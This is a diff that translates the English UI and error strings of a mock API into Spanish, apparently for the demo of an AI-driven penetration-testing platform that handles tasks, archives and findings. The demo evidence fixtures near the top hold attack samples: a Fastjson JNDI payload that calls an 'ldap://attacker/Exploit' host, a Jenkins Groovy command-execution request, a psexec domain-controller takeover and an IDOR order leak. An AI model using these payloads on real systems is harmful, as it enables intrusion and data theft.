@@ -71,20 +71,20 @@ interface MockBindingSeed {
 // eligen peticiones que correspondan a la semántica de la vulnerabilidad, para que el bloque
 // «Tráfico asociado» de la página de detalle de la demo se vea real.
 const mockFindingTrafficSeeds: Record<string, MockBindingSeed[]> = {
-  "f-1": [{ traffic_id: "x-2", role: "proof", note: "q Parameter injection payload: response shows MSSQL error." }],
+  "f-1": [{ traffic_id: "x-2", role: "proof", note: "parámetro q, carga de inyección: la respuesta muestra un error de MSSQL." }],
   "f-2": [
-    { traffic_id: "x-8", role: "baseline", note: "My order id=1001 used as normal control." },
-    { traffic_id: "x-9", role: "proof", note: "Modify id=1002 to over-privilegedly read another user's order." },
+    { traffic_id: "x-8", role: "baseline", note: "Mi pedido id=1001 usado como control normal." },
+    { traffic_id: "x-9", role: "proof", note: "Cambiar id=1002 para leer el pedido de otro usuario con privilegios excesivos." },
   ],
   "f-12": [
-    { traffic_id: "x-15", role: "proof", note: "Fastjson @type JNDI payload, Trigger reverse connection." },
-    { traffic_id: "x-16", role: "verification", note: "Second request confirms command execution." },
+    { traffic_id: "x-15", role: "proof", note: "Fastjson @type carga JNDI, dispara la conexión inversa." },
+    { traffic_id: "x-16", role: "verification", note: "La segunda solicitud confirma la ejecución de comandos." },
   ],
   "f-15": [
-    { traffic_id: "x-17", role: "baseline", note: "Jenkins Script Console Unauthenticated access possible." },
-    { traffic_id: "x-18", role: "proof", note: "scriptText Execute Groovy command and return output SYSTEM." },
+    { traffic_id: "x-17", role: "baseline", note: "Jenkins: la consola de scripts es accesible sin autenticación." },
+    { traffic_id: "x-18", role: "proof", note: "scriptText ejecuta un comando Groovy y devuelve la salida: SYSTEM." },
   ],
-  "f-17": [{ traffic_id: "x-19", role: "proof", note: "psexec Log into domain controller using svc_deploy DC01." }],
+  "f-17": [{ traffic_id: "x-19", role: "proof", note: "psexec: iniciar sesión en el controlador de dominio con svc_deploy: DC01." }],
 };
 
 // La demo usa cuerpos de mensaje fijos para que Request/Response no aparezcan en blanco en el detalle.
@@ -96,16 +96,16 @@ const mockEvidenceBodies: Record<string, { req: string; resp: string }> = {
   "x-8": { req: "", resp: '{"order_id":1001,"user_id":42,"amount":199.00}' },
   "x-9": {
     req: "",
-    resp: '{"order_id":1002,"user_id":77,"amount":1299.00,"address":"Chaoyang District, Beijing ****","phone":"138****6021"}',
+    resp: '{"order_id":1002,"user_id":77,"amount":1299.00,"address":"Distrito de Chaoyang, Beijing ****","phone":"138****6021"}',
   },
   "x-15": {
     req: '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}',
     resp: '{"status":"error","message":"internal server error"}',
   },
   "x-16": { req: '{"cmd":"id"}', resp: '{"status":"ok","out":"uid=33(www-data) gid=33(www-data)"}' },
-  "x-17": { req: "", resp: "<html><title>Jenkins Script Console</title>..." },
+  "x-17": { req: "", resp: "<html><title>Consola de scripts de Jenkins</title>..." },
   "x-18": { req: "script=println 'whoami'.execute().text", resp: "nt authority\\system" },
-  "x-19": { req: "[psexec] acme/svc_deploy@10.10.10.10", resp: "[*] Got SYSTEM on DC01" },
+  "x-19": { req: "[psexec] acme/svc_deploy@10.10.10.10", resp: "[*] Se obtuvo SYSTEM en DC01" },
 };
 
 // Estado en tiempo de ejecución: finding id → lista de vínculos (se puede agregar, quitar, editar y
@@ -185,9 +185,9 @@ function advanceMockRetests() {
     if (Date.now() - Date.parse(retest.created_at) < 15000) continue;
     retest.status = "completed";
     retest.verdict = "inconclusive";
-    retest.summary = "Demo environment did not perform real verification; cannot confirm current vulnerability status.";
+    retest.summary = "El entorno de demo no hizo una verificación real; no se puede confirmar el estado actual de la vulnerabilidad.";
     retest.evidence =
-      "### Demo record\n\nOriginal vulnerability linked. This environment has no real Agent connection or target requests; please retest in production deployment.";
+      "### Registro de demo\n\nVulnerabilidad original enlazada. Este entorno no tiene un agente real conectado ni hace solicitudes al objetivo; vuelve a probar en el despliegue de producción.";
     retest.finished_at = new Date().toISOString();
     mockRetestMessages[retest.conversation_id].push({
       seq: 3,
@@ -205,7 +205,7 @@ function stopMockRetest(conversationID: number) {
     if (retest.conversation_id !== conversationID || !["pending", "running"].includes(retest.status)) continue;
     retest.status = "stopped";
     retest.finished_at = new Date().toISOString();
-    retest.error = "Demo retest stopped";
+    retest.error = "Reprueba de demo detenida";
   }
 }
 const mockIntents = structuredClone(D.intents);
@@ -266,12 +266,12 @@ function publicMockTask(task: Task): Task {
 
 function mockArchiveTask(taskID: string): MockTaskArchive {
   const task = mockTasks.find((item) => item.id === taskID);
-  if (!task) throw new Error("Task does not exist");
+  if (!task) throw new Error("La tarea no existe");
   if (!["paused", "done", "failed", "timeout"].includes(task.status) && !task.paused) {
-    throw new Error(task.queued ? "Queued tasks must be paused first" : "Running Tasks Must Be Paused First");
+    throw new Error(task.queued ? "Primero hay que pausar las tareas en cola" : "Primero hay que pausar las tareas en ejecución");
   }
   const existing = mockTaskArchives.find((item) => item.task_id === mockArchiveTaskID(taskID));
-  if (existing) throw new Error("Task is already in the archive queue");
+  if (existing) throw new Error("La tarea ya está en la cola de archivado");
   const dependent = mockTasks.find(
     (candidate) =>
       candidate.id !== taskID &&
@@ -282,7 +282,7 @@ function mockArchiveTask(taskID: string): MockTaskArchive {
           (archive.state === "archive_queued" || archive.state === "archiving"),
       ),
   );
-  if (dependent) throw new Error(`Task has unarchived dependencies #${dependent.id} Directly inherited; cannot archive yet`);
+  if (dependent) throw new Error(`La tarea tiene dependencias sin archivar #${dependent.id} heredadas directamente; aún no se puede archivar`);
 
   const numericTaskID = mockArchiveTaskID(taskID);
   const assetIDs = mockAssets.filter((asset) => asset.task_ids.includes(numericTaskID)).map((asset) => asset.id);
@@ -299,7 +299,7 @@ function mockArchiveTask(taskID: string): MockTaskArchive {
     id: nextMockTaskArchiveID++,
     task_id: numericTaskID,
     state: "archive_queued",
-    phase: "Waiting to Archive",
+    phase: "En espera de archivar",
     progress: 0,
     format_version: 1,
     original_size: 0,
@@ -339,14 +339,14 @@ function mockArchiveTask(taskID: string): MockTaskArchive {
   setTimeout(() => {
     if (archive.state !== "archive_queued") return;
     archive.state = "archiving";
-    archive.phase = "Compress task data";
+    archive.phase = "Comprimir los datos de la tarea";
     archive.progress = 55;
     archive.updated_at = new Date().toISOString();
   }, 100);
   setTimeout(() => {
     if (archive.state !== "archiving" && archive.state !== "archive_queued") return;
     archive.state = "ready";
-    archive.phase = "Archive completed";
+    archive.phase = "Archivado completado";
     archive.progress = 100;
     archive.archived_at = new Date().toISOString();
     archive.updated_at = archive.archived_at;
@@ -365,16 +365,16 @@ function mockArchiveTask(taskID: string): MockTaskArchive {
 }
 
 function mockRestoreArchive(archive: MockTaskArchive): void {
-  if (archive.state !== "ready" && archive.state !== "restore_failed") throw new Error("Current archive state cannot be restored");
+  if (archive.state !== "ready" && archive.state !== "restore_failed") throw new Error("El estado de archivado actual no se puede restaurar");
   archive.state = "restore_queued";
-  archive.phase = "Waiting to Restore";
+  archive.phase = "En espera de restaurar";
   archive.progress = 0;
   archive.error = undefined;
   archive.updated_at = new Date().toISOString();
   setTimeout(() => {
     if (archive.state !== "restore_queued") return;
     archive.state = "restoring";
-    archive.phase = "Restore task data";
+    archive.phase = "Restaurar los datos de la tarea";
     archive.progress = 60;
     archive.updated_at = new Date().toISOString();
   }, 100);
@@ -399,20 +399,20 @@ function mockRestoreArchive(archive: MockTaskArchive): void {
 }
 
 function mockDeleteArchive(archive: MockTaskArchive): void {
-  if (archive.state !== "ready" && archive.state !== "delete_failed") throw new Error("Current archive status cannot be permanently deleted");
+  if (archive.state !== "ready" && archive.state !== "delete_failed") throw new Error("El estado de archivado actual no se puede eliminar de forma permanente");
   const dependent = mockTaskArchives.find(
     (candidate) => candidate.id !== archive.id && candidate.source_task_ids.includes(archive.task_id),
   );
-  if (dependent) throw new Error(`Archive still referenced by tasks #${dependent.task_id} Has dependencies, cannot permanently delete`);
+  if (dependent) throw new Error(`El archivo todavía está referenciado por tareas #${dependent.task_id} que tienen dependencias; no se puede eliminar de forma permanente`);
   archive.state = "delete_queued";
-  archive.phase = "Pending permanent deletion";
+  archive.phase = "Pendiente de eliminación permanente";
   archive.progress = 0;
   archive.error = undefined;
   archive.updated_at = new Date().toISOString();
   setTimeout(() => {
     if (archive.state !== "delete_queued") return;
     archive.state = "deleting";
-    archive.phase = "Delete archive package";
+    archive.phase = "Borrar el paquete de archivado";
     archive.progress = 70;
   }, 100);
   setTimeout(() => {
@@ -670,7 +670,7 @@ function mockBuildAssetTree(list: (typeof mockFindings)[number][]): MockAssetTre
   const unassigned: MockAssetTreeNode = {
     key: UNASSIGNED_ASSET,
     kind: "none",
-    label: "No associated assets",
+    label: "Sin activos asociados",
     self: 0,
     total: 0,
     critical: 0,
@@ -819,7 +819,7 @@ function mockScopeRows(
 function mockProfileResolution(profileID: number | undefined, source: TaskLLMResolution["source"]): TaskLLMResolution {
   const profile = D.llmProfiles.find((item) => Number(item.id) === profileID);
   if (!profile) {
-    return { name: "", format: "", model: "", source, available: false, reason: "LLM Configuration does not exist" };
+    return { name: "", format: "", model: "", source, available: false, reason: "La configuración del LLM no existe" };
   }
   return {
     profile_id: Number(profile.id),
@@ -828,7 +828,7 @@ function mockProfileResolution(profileID: number | undefined, source: TaskLLMRes
     model: profile.model,
     source,
     available: Boolean(profile.api_key_hint),
-    reason: profile.api_key_hint ? undefined : "LLM Configuration not set API Key",
+    reason: profile.api_key_hint ? undefined : "La configuración del LLM no tiene API Key",
   };
 }
 
@@ -849,7 +849,7 @@ function mockRoleResolution(task: Task, agentKey: "mainagent" | "planner" | "wor
         model: "",
         source: "task_chain",
         available: false,
-        reason: "Task LLM config chain quota exhausted",
+        reason: "Se agotó la cuota de la cadena de configuración de LLM de la tarea",
       };
     }
     return mockProfileResolution(task.active_llm_profile_id, "task_chain");
@@ -857,7 +857,7 @@ function mockRoleResolution(task: Task, agentKey: "mainagent" | "planner" | "wor
   const globalProfile = D.llmProfiles.find((item) => item.is_default);
   if (globalProfile) return mockProfileResolution(Number(globalProfile.id), "global_profile");
   return {
-    name: "Global configuration",
+    name: "Configuración global",
     format: D.llmConfig.provider,
     model: D.llmConfig.model,
     source: "environment",
@@ -868,7 +868,7 @@ function mockRoleResolution(task: Task, agentKey: "mainagent" | "planner" | "wor
 function bodyIDs(value: unknown): string[] {
   if (!Array.isArray(value)) return [];
   const ids = [...new Set(value.map((item) => String(item)).filter(Boolean))];
-  if (ids.length > 100) throw new Error("Batch operations support up to 100 items ID");
+  if (ids.length > 100) throw new Error("Las operaciones en lote admiten hasta 100 ID");
   return ids;
 }
 
@@ -885,10 +885,10 @@ let nextMockWorkerMessageActivitySeq = mockActivity.reduce((maximum, item) => Ma
 
 function controlMockIntent(id: string, action: "pause" | "resume"): MockIntentControlResult {
   const intent = mockIntents.find((item) => item.id === id);
-  if (!intent) return { ok: false, error: "Intent does not exist" };
+  if (!intent) return { ok: false, error: "La intención no existe" };
   const requiredState = action === "pause" ? "running" : "paused";
   if (intent.inherited || intent.state !== requiredState) {
-    return { ok: false, state: intent.state, error: "Worker Status changed" };
+    return { ok: false, state: intent.state, error: "Cambió el estado del worker" };
   }
   intent.state = action === "pause" ? "paused" : "open";
   return { ok: true, state: intent.state };
@@ -901,11 +901,11 @@ function sendMockWorkerMessage(
 ): MockIntentControlResult & { activitySeq?: number; requestId?: string } {
   const normalizedMessage = message.trim();
   const normalizedRequestId = requestId.trim();
-  if (!normalizedRequestId) return { ok: false, error: "request_id Cannot be empty" };
+  if (!normalizedRequestId) return { ok: false, error: "request_id no puede estar vacío" };
   const previous = mockWorkerMessages.get(normalizedRequestId);
   if (previous) {
     if (previous.intentId !== id || previous.message !== normalizedMessage) {
-      return { ok: false, error: "request_id Already used by another Worker message" };
+      return { ok: false, error: "request_id ya lo usó otro mensaje de worker" };
     }
     return {
       ok: true,
@@ -915,13 +915,13 @@ function sendMockWorkerMessage(
     };
   }
   const intent = mockIntents.find((item) => item.id === id);
-  if (!intent) return { ok: false, error: "Intent does not exist" };
+  if (!intent) return { ok: false, error: "La intención no existe" };
   if (intent.inherited || intent.state !== "paused") {
-    return { ok: false, state: intent.state, error: "Only paused Workers can send messages; pause first" };
+    return { ok: false, state: intent.state, error: "Solo los workers en pausa pueden enviar mensajes; pausa primero" };
   }
-  if (!normalizedMessage) return { ok: false, state: intent.state, error: "Message cannot be empty" };
+  if (!normalizedMessage) return { ok: false, state: intent.state, error: "El mensaje no puede estar vacío" };
   if (Array.from(normalizedMessage).length > 4000) {
-    return { ok: false, state: intent.state, error: "Message cannot exceed 4000 characters" };
+    return { ok: false, state: intent.state, error: "El mensaje no puede superar los 4000 caracteres" };
   }
 
   // El endpoint real pasa la intención de paused a running, registra el turno del usuario y la ejecuta
@@ -955,13 +955,13 @@ function sendMockWorkerMessage(
 
 function controlMockTask(id: string, action: "pause" | "resume"): BatchControlItem {
   const task = mockTasks.find((item) => item.id === id);
-  if (!task) return { id, ok: false, error: "Task does not exist" };
+  if (!task) return { id, ok: false, error: "La tarea no existe" };
   if (task.status === "done" || task.status === "failed" || task.status === "timeout") {
-    return { id, ok: false, status: task.status, error: "Terminal tasks cannot be controlled" };
+    return { id, ok: false, status: task.status, error: "Las tareas en estado terminal no se pueden controlar" };
   }
   if (action === "pause") {
     if (task.paused || task.status === "paused") {
-      return { id, ok: false, status: task.status, error: "Task is already paused" };
+      return { id, ok: false, status: task.status, error: "La tarea ya está en pausa" };
     }
     task.paused = true;
     task.queued = false;
@@ -969,7 +969,7 @@ function controlMockTask(id: string, action: "pause" | "resume"): BatchControlIt
     task.engine_mode = "paused";
   } else {
     if (!task.paused && task.status !== "paused") {
-      return { id, ok: false, status: task.status, error: "Task is not paused" };
+      return { id, ok: false, status: task.status, error: "La tarea no está en pausa" };
     }
     task.paused = false;
     task.queued = false;
@@ -1102,18 +1102,18 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "task-archives" && seg.length === 2 && m === "GET") {
     const archive = mockTaskArchives.find((item) => item.id === Number(seg[1]));
-    if (!archive) throw new Error("Archive not found");
+    if (!archive) throw new Error("Archivo no encontrado");
     return publicMockTaskArchive(archive);
   }
   if (seg[0] === "task-archives" && seg[2] === "restore" && seg.length === 3 && m === "POST") {
     const archive = mockTaskArchives.find((item) => item.id === Number(seg[1]));
-    if (!archive) throw new Error("Archive not found");
+    if (!archive) throw new Error("Archivo no encontrado");
     mockRestoreArchive(archive);
     return publicMockTaskArchive(archive);
   }
   if (seg[0] === "task-archives" && seg.length === 2 && m === "DELETE") {
     const archive = mockTaskArchives.find((item) => item.id === Number(seg[1]));
-    if (!archive) throw new Error("Archive not found");
+    if (!archive) throw new Error("Archivo no encontrado");
     mockDeleteArchive(archive);
     return publicMockTaskArchive(archive);
   }
@@ -1121,7 +1121,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const ids = bodyIDs(b.archive_ids).map(Number);
     const items = ids.map<ArchiveBatchItem>((id) => {
       const archive = mockTaskArchives.find((item) => item.id === id);
-      if (!archive) return { id: String(id), archive_id: id, ok: false, queued: false, error: "Archive not found" };
+      if (!archive) return { id: String(id), archive_id: id, ok: false, queued: false, error: "Archivo no encontrado" };
       try {
         mockRestoreArchive(archive);
         return { id: String(id), archive_id: id, ok: true, queued: true };
@@ -1135,7 +1135,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const ids = bodyIDs(b.archive_ids).map(Number);
     const items = ids.map<ArchiveBatchItem>((id) => {
       const archive = mockTaskArchives.find((item) => item.id === id);
-      if (!archive) return { id: String(id), archive_id: id, ok: false, queued: false, error: "Archive not found" };
+      if (!archive) return { id: String(id), archive_id: id, ok: false, queued: false, error: "Archivo no encontrado" };
       try {
         mockDeleteArchive(archive);
         return { id: String(id), archive_id: id, ok: true, queued: true };
@@ -1172,7 +1172,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
         byID.set(id, { id, ok: false, queued: false, error: (error as Error).message });
       }
     }
-    return { items: requested.map((id) => byID.get(id) ?? { id, ok: false, queued: false, error: "Task does not exist" }) };
+    return { items: requested.map((id) => byID.get(id) ?? { id, ok: false, queued: false, error: "La tarea no existe" }) };
   }
   if (seg[0] === "tasks" && seg[2] === "archive" && seg.length === 3 && m === "POST") {
     return publicMockTaskArchive(mockArchiveTask(seg[1]));
@@ -1192,17 +1192,17 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const sourceTaskIDs = [...((b.source_task_ids as string[] | undefined) ?? [])];
     const companyIDs = [...new Set((b.company_ids as number[] | undefined) ?? [])];
     if (companyIDs.some((companyID) => !mockCompanies.some((company) => company.id === companyID))) {
-      throw new Error("Associated enterprise does not exist or is invalid");
+      throw new Error("La empresa asociada no existe o no es válida");
     }
     const categoryID = typeof b.category_id === "number" ? b.category_id : undefined;
     const category = categoryID === undefined ? undefined : mockTaskCategories.find((item) => item.id === categoryID);
-    if (categoryID !== undefined && !category) throw new Error("Task category does not exist");
+    if (categoryID !== undefined && !category) throw new Error("La categoría de la tarea no existe");
     const created: Task = {
       id,
       name: String(b.name ?? ""),
       category_id: category?.id,
       category_name: category?.name,
-      description: String(b.description ?? "New Task"),
+      description: String(b.description ?? "Tarea nueva"),
       goal: String(b.goal ?? ""),
       status: "created",
       created_at: now.toISOString(),
@@ -1232,7 +1232,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       const company = mockCompanies.find((candidate) => candidate.id === asset.company_id);
       setMockTaskAssetSource(id, asset.id, {
         task_source: "company",
-        task_source_summary: `Enterprise associated at task creation: ${company?.name ?? `#${asset.company_id}`}`,
+        task_source_summary: `Empresa asociada al crear la tarea: ${company?.name ?? `#${asset.company_id}`}`,
         task_source_node_id: undefined,
       });
     }
@@ -1244,9 +1244,9 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/task-categories" && m === "GET") return { categories: mockTaskCategorySnapshot() };
   if (path === "/task-categories" && m === "POST") {
     const name = normalizedTemplateName(b.name);
-    if (!name) throw new Error("Category name cannot be empty");
+    if (!name) throw new Error("El nombre de la categoría no puede estar vacío");
     if (mockTaskCategories.some((category) => category.name.toLowerCase() === name.toLowerCase())) {
-      throw new Error("Category name already exists");
+      throw new Error("El nombre de la categoría ya existe");
     }
     const now = new Date().toISOString();
     const category: TaskCategory = {
@@ -1261,11 +1261,11 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "task-categories" && seg.length === 2 && m === "PATCH") {
     const category = mockTaskCategories.find((item) => item.id === Number(seg[1]));
-    if (!category) throw new Error("Task category does not exist");
+    if (!category) throw new Error("La categoría de la tarea no existe");
     const name = normalizedTemplateName(b.name);
-    if (!name) throw new Error("Category name cannot be empty");
+    if (!name) throw new Error("El nombre de la categoría no puede estar vacío");
     if (mockTaskCategories.some((item) => item.id !== category.id && item.name.toLowerCase() === name.toLowerCase())) {
-      throw new Error("Category name already exists");
+      throw new Error("El nombre de la categoría ya existe");
     }
     category.name = name;
     category.updated_at = new Date().toISOString();
@@ -1277,7 +1277,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (seg[0] === "task-categories" && seg.length === 2 && m === "DELETE") {
     const categoryID = Number(seg[1]);
     const index = mockTaskCategories.findIndex((item) => item.id === categoryID);
-    if (index < 0) throw new Error("Task category does not exist");
+    if (index < 0) throw new Error("La categoría de la tarea no existe");
     mockTaskCategories.splice(index, 1);
     for (const task of mockTasks) {
       if (task.category_id !== categoryID) continue;
@@ -1289,13 +1289,13 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/tasks/category/batch" && m === "POST") {
     const requested = Array.isArray(b.task_ids) ? b.task_ids.map(String) : [];
     const taskIDs = [...new Set(requested)];
-    if (taskIDs.length === 0 || taskIDs.length > 100) throw new Error("task_ids Quantity must be 1-100");
+    if (taskIDs.length === 0 || taskIDs.length > 100) throw new Error("La cantidad de task_ids debe ser de 1 a 100");
     const categoryID = typeof b.category_id === "number" ? b.category_id : undefined;
     const category = categoryID === undefined ? undefined : mockTaskCategories.find((item) => item.id === categoryID);
-    if (categoryID !== undefined && !category) throw new Error("Task category does not exist");
+    if (categoryID !== undefined && !category) throw new Error("La categoría de la tarea no existe");
     const items = taskIDs.map((id) => {
       const task = mockTasks.find((item) => item.id === id);
-      if (!task) return { id, ok: false, error: "task not found" };
+      if (!task) return { id, ok: false, error: "tarea no encontrada" };
       task.category_id = category?.id;
       task.category_name = category?.name;
       return { id, ok: true };
@@ -1307,10 +1307,10 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "tasks" && seg[2] === "category" && seg.length === 3 && m === "PATCH") {
     const task = mockTasks.find((item) => item.id === seg[1]);
-    if (!task) throw new Error("Task does not exist");
+    if (!task) throw new Error("La tarea no existe");
     const categoryID = typeof b.category_id === "number" ? b.category_id : undefined;
     const category = categoryID === undefined ? undefined : mockTaskCategories.find((item) => item.id === categoryID);
-    if (categoryID !== undefined && !category) throw new Error("Task category does not exist");
+    if (categoryID !== undefined && !category) throw new Error("La categoría de la tarea no existe");
     task.category_id = category?.id;
     task.category_name = category?.name;
     return task;
@@ -1321,11 +1321,11 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const name = normalizedTemplateName(b.name);
     const description = String(b.description ?? "").trim();
     const goal = String(b.goal ?? "").trim();
-    if (!name || !description || !goal) throw new Error("Please fill in template name, description, and target");
+    if (!name || !description || !goal) throw new Error("Completa el nombre, la descripción y el objetivo de la plantilla");
     if (
       mockTaskTemplates.some((template) => normalizedTemplateName(template.name).toLowerCase() === name.toLowerCase())
     ) {
-      throw new Error("Template name already exists");
+      throw new Error("El nombre de la plantilla ya existe");
     }
     const nextID = mockTaskTemplates.reduce((max, template) => Math.max(max, template.id), 0) + 1;
     const created: TaskTemplate = {
@@ -1345,13 +1345,13 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const name = typeof b.name === "string" ? normalizedTemplateName(b.name) : template.name;
     const description = typeof b.description === "string" ? b.description.trim() : template.description;
     const goal = typeof b.goal === "string" ? b.goal.trim() : template.goal;
-    if (!name || !description || !goal) throw new Error("Please fill in template name, description, and target");
+    if (!name || !description || !goal) throw new Error("Completa el nombre, la descripción y el objetivo de la plantilla");
     if (
       mockTaskTemplates.some(
         (item) => item.id !== template.id && normalizedTemplateName(item.name).toLowerCase() === name.toLowerCase(),
       )
     ) {
-      throw new Error("Template name already exists");
+      throw new Error("El nombre de la plantilla ya existe");
     }
     template.name = name;
     template.description = description;
@@ -1368,12 +1368,12 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "tasks" && seg.length === 2 && m === "GET") {
     const task = mockTasks.find((item) => item.id === seg[1]);
-    if (!task) throw new Error("Task does not exist");
+    if (!task) throw new Error("La tarea no existe");
     return publicMockTask(task);
   }
   if (seg[0] === "tasks" && seg.length === 2 && m === "PATCH") {
     const task = mockTasks.find((item) => item.id === seg[1]);
-    if (!task) throw new Error("Task does not exist");
+    if (!task) throw new Error("La tarea no existe");
     if (typeof b.name === "string") task.name = b.name.trim();
     if (typeof b.pinned === "boolean") {
       task.pinned = b.pinned;
@@ -1455,7 +1455,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "tasks" && seg[2] === "llm" && seg[3] === "resolution" && m === "GET") {
     const task = mockTasks.find((item) => item.id === seg[1]);
-    if (!task) throw new Error("Task does not exist");
+    if (!task) throw new Error("La tarea no existe");
     return {
       mainagent: mockRoleResolution(task, "mainagent"),
       planner: mockRoleResolution(task, "planner"),
@@ -1476,7 +1476,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
         intent.inherited ||
         (intent.state !== "running" && intent.state !== "paused" && intent.state !== "open")
       ) {
-        throw new Error("Worker Status changed");
+        throw new Error("Cambió el estado del worker");
       }
       const numId = Number(id.replace(/\D/g, "")) || 0;
       if (b.mode === "hard") {
@@ -1500,13 +1500,13 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     }
     const action = b.action === "resume" ? "resume" : "pause";
     const result = controlMockIntent(id, action);
-    if (!result.ok) throw new Error(result.error ?? "Worker Status changed");
+    if (!result.ok) throw new Error(result.error ?? "Cambió el estado del worker");
     return { id: Number(id.replace(/\D/g, "")) || 0, state: result.state };
   }
   if (seg[0] === "tasks" && seg[2] === "intents" && seg[4] === "messages" && m === "POST") {
     const id = seg[3];
     const result = sendMockWorkerMessage(id, String(b.message ?? ""), String(b.request_id ?? ""));
-    if (!result.ok) throw new Error(result.error ?? "Worker Status changed");
+    if (!result.ok) throw new Error(result.error ?? "Cambió el estado del worker");
     return {
       id: Number(id.replace(/\D/g, "")) || 0,
       state: result.state ?? "running",
@@ -1517,7 +1517,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (seg[0] === "tasks" && seg.length === 3 && seg[2] === "control" && m === "POST") {
     const action = b.action === "resume" ? "resume" : "pause";
     const result = controlMockTask(seg[1], action);
-    if (!result.ok) throw new Error(result.error ?? "Task status has changed");
+    if (!result.ok) throw new Error(result.error ?? "El estado de la tarea cambió");
     const task = mockTasks.find((item) => item.id === seg[1]);
     return { id: seg[1], paused: Boolean(task?.paused), queued: Boolean(task?.queued), status: task?.status ?? "" };
   }
@@ -1668,13 +1668,13 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (seg[0] === "tasks" && seg[2] === "assets" && seg.length === 3 && m === "POST") {
     const task = mockTasks.find((item) => item.id === seg[1]);
     const numericTaskID = mockTaskAssetID(seg[1]);
-    if (!task || numericTaskID === undefined) throw new Error("Task does not exist");
+    if (!task || numericTaskID === undefined) throw new Error("La tarea no existe");
     if (Array.isArray(b.scope)) {
-      if (b.scope.length === 0) throw new Error("Please enter a valid testing scope");
+      if (b.scope.length === 0) throw new Error("Ingresa un alcance de pruebas válido");
       const rules: CompanyScopeRule[] = b.scope.map((candidate, index) => {
         if (typeof candidate === "string") {
           const issue = classifyCompanyScopeLine(candidate, index + 1);
-          if (!issue.rule || issue.error) throw new Error(`Page ${index + 1} Range is invalid: ${issue.error ?? "Unable to recognize"}`);
+          if (!issue.rule || issue.error) throw new Error(`Página ${index + 1}: el rango no es válido: ${issue.error ?? "No se pudo reconocer"}`);
           return issue.rule;
         }
         const item = candidate as { kind?: unknown; value?: unknown };
@@ -1683,8 +1683,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
           item?.kind && isCompanyScopeKind(item.kind)
             ? { kind: item.kind, value }
             : classifyCompanyScopeLine(value, index + 1).rule;
-        const error = rule ? companyScopeRuleError(rule) : "Unable to recognize";
-        if (!rule || error) throw new Error(`Page ${index + 1} Range is invalid: ${error}`);
+        const error = rule ? companyScopeRuleError(rule) : "No se pudo reconocer";
+        if (!rule || error) throw new Error(`Página ${index + 1}: el rango no es válido: ${error}`);
         return rule;
       });
       const mutation: TaskAssetScopeMutation = {
@@ -1705,7 +1705,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
           task_id: numericTaskID,
           kind: rule.kind === "domain" ? "root_domain" : rule.kind,
           source: "manual",
-          reason: "User manually added on the test asset page",
+          reason: "Agregado manualmente por el usuario en la página de activos de prueba",
         };
         if (rule.kind === "domain") scope.domain = normalized;
         else if (rule.kind === "ip") scope.net = `${normalized}/${normalized.includes(":") ? 128 : 32}`;
@@ -1745,7 +1745,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
         }
         setMockTaskAssetSource(seg[1], asset.id, {
           task_source: "manual",
-          task_source_summary: "User manually added on the test asset page",
+          task_source_summary: "Agregado manualmente por el usuario en la página de activos de prueba",
           task_source_node_id: undefined,
         });
       }
@@ -1754,9 +1754,9 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     }
     const ids = [...new Set(Array.isArray(b.asset_ids) ? b.asset_ids.map(Number) : [])];
     const sourceSummary = String(b.source_summary ?? "").trim();
-    if (ids.length === 0 || ids.length > 100 || !sourceSummary) throw new Error("Please select an asset and provide source description");
+    if (ids.length === 0 || ids.length > 100 || !sourceSummary) throw new Error("Selecciona un activo e indica la descripción del origen");
     const requestedAssets = ids.map((id) => mockAssets.find((asset) => asset.id === id));
-    if (requestedAssets.some((asset) => !asset)) throw new Error("Asset does not exist");
+    if (requestedAssets.some((asset) => !asset)) throw new Error("El activo no existe");
     const mutation: TaskAssetMutation = { requested: ids.length, attached: 0, existing: 0 };
     for (const asset of requestedAssets) {
       if (!asset) continue;
@@ -1776,8 +1776,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (seg[0] === "tasks" && seg[2] === "assets" && seg.length === 4 && m === "DELETE") {
     const numericTaskID = mockTaskAssetID(seg[1]);
     const asset = mockAssets.find((item) => item.id === Number(seg[3]));
-    if (numericTaskID === undefined || !asset) throw new Error("Task or asset does not exist");
-    if (!asset.task_ids.includes(numericTaskID)) throw new Error("Asset is not linked to the current task");
+    if (numericTaskID === undefined || !asset) throw new Error("La tarea o el activo no existen");
+    if (!asset.task_ids.includes(numericTaskID)) throw new Error("El activo no está vinculado a la tarea actual");
     asset.task_ids = asset.task_ids.filter((id) => id !== numericTaskID);
     deleteMockTaskAssetSources(seg[1], asset.id);
     return { detached: asset.id };
@@ -1786,11 +1786,11 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     let mappings: Array<{ intentID: string; assetID: number; summary: string }> = [];
     if (seg[1] === "t-acme-web") {
       mappings = [
